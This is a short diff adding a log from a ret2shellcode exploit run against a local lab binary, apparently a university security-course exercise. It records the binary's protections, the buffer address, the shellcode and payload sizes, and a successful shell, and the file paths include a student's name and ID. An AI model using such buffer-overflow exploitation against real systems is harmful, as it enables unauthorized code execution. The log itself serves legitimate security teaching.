@@ -1,0 +1,8 @@
+[*] 目标 attachments/ret2shellcode_rwx
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] buf2 = 0x804a080，shellcode 44 字节
+[*] payload 116 字节：shellcode + 填充 + buf2 地址
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx': pid 493
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2shellcode_rwx' stopped with exit code 0 (pid 493)
+[+] ret2shellcode 利用成功，shell 中 id -un = venus，uid = 1000
